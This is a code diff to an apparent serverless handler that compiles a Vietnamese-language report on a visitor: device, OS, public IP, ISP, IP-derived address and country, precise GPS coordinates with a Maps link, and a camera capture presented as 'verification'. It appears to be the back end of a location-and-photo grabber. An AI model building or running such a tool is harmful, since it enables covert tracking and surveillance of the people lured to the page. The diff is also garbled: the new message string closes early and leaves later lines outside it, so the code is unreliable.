@@ -49,20 +49,42 @@ export default async function handler(req) {
       );
     }
 
-    // 4. TẠO CAPTION KHI CÓ ẢNH
-    const finalCaption = `
-📡 [THÔNG TIN TRUY CẬP & ẢNH XÁC THỰC]
 
-🕒 Thời gian: ${clientData.time || new Date().toLocaleString("vi-VN")}
+const body = await req.json();
+const clientData = body.clientData || {};
+
+const lat = clientData.location?.lat;
+const lon = clientData.location?.lon;
+const accuracy = clientData.location?.accuracy;
+
+const hasGPS =
+  typeof lat === "number" &&
+  typeof lon === "number" &&
+  Number.isFinite(lat) &&
+  Number.isFinite(lon) &&
+  lat >= -90 &&
+  lat <= 90 &&
+  lon >= -180 &&
+  lon <= 180;
+
+const mapsURL = hasGPS
+  ? `https://www.google.com/maps?q=${lat},${lon}`
+  : "Không được cấp quyền GPS";
+
+const message = `
+🕒 Thời gian: ${clientData.time || "Unknown"}
 📱 Thiết bị: ${clientData.device || "Unknown"}
 🖥️ Hệ điều hành: ${clientData.os || "Unknown"}
-🌍 IP dân cư: ${userIP}
-🏢 ISP: ${geo.asName || "VNNIC"}
-🏙️ Địa chỉ: ${address}
-🌎 Quốc gia: ${geo.countryName || "Việt Nam"}
-📍 Vĩ độ: ${lat}
-📍 Kinh độ: ${lon}
-📌 Google Maps: http://googleusercontent.com/maps.google.com/${lat},${lon}
+🌍 IP công khai: ${userIP}
+🏢 ISP: ${geo.asName || "Không xác định"}
+🏙️ Địa chỉ theo IP: ${address}
+🌎 Quốc gia theo IP: ${geo.countryName || "Không xác định"}
+📍 Vĩ độ GPS: ${hasGPS ? lat : "Không có"}
+📍 Kinh độ GPS: ${hasGPS ? lon : "Không có"}
+🎯 Sai số GPS: ${Number.isFinite(accuracy) ? accuracy + " mét" : "Không xác định"}
+📌 Google Maps: ${mapsURL}
+`;
+
 📸 Camera: ${clientData.camera || "✅ Đã chụp thành công"}
 
 ⚠️ Ghi chú: Thông tin có khả năng chưa chính xác 100%.
